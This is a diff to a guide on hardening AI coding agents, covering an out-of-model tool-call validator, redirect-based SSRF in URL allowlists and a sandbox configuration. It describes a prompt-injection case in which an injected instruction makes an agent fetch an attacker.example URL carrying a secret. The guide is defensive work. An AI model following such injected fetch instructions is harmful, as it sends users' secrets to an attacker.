@@ -160,13 +160,16 @@ def validate_tool_call(tool, args, context):
 Four properties make this the strongest layer you can build cheaply:
 
 It runs **outside the model**, so no prompt affects it. It sees the **resolved** argument — the
-actual path after `..` collapses, the actual hostname after redirects are considered — which is
-where path-traversal and SSRF attempts become visible. It can consult **session state**, so
-"read-only in review mode" is enforceable rather than requested. And it is **ordinary code**,
-which means you can unit-test it, and a guardrail you can test is one you can trust.
+actual path after `..` collapses — which is where path-traversal attempts become visible. It can
+consult **session state**, so "read-only in review mode" is enforceable rather than requested.
+And it is **ordinary code**, which means you can unit-test it, and a guardrail you can trust.
 
 The URL allowlist deserves its own note: it is the difference between an agent that can read the
-web and an agent that can *send* your data anywhere. An injected instruction to fetch
+web and an agent that can *send* your data anywhere. Checking the hostname of the requested URL
+is necessary but not sufficient — an allowlisted host can still 302 you to a private or
+disallowed one. Disable redirects on the HTTP client, or validate each redirect destination and
+its resolved IP (including private and link-local ranges) before following it; either way, do
+the check on the address you are actually about to connect to. An injected instruction to fetch
 `https://attacker.example/collect?data=<secret>` is a complete exfiltration path through a tool
 whose name is `http_request` and whose purpose is entirely legitimate.
 
@@ -315,12 +318,11 @@ $EDITOR ~/.codex/config.toml
 ~~~
 
 ~~~toml
-[sandbox]
-mode = "workspace-write"
-network_access = false
+sandbox_mode = "workspace-write"
+approval_policy = "on-request"
 
-[approval]
-policy = "on-request"
+[sandbox_workspace_write]
+network_access = false
 ~~~
 
 Add the advisory layer in `AGENTS.md`, where it applies to every session:
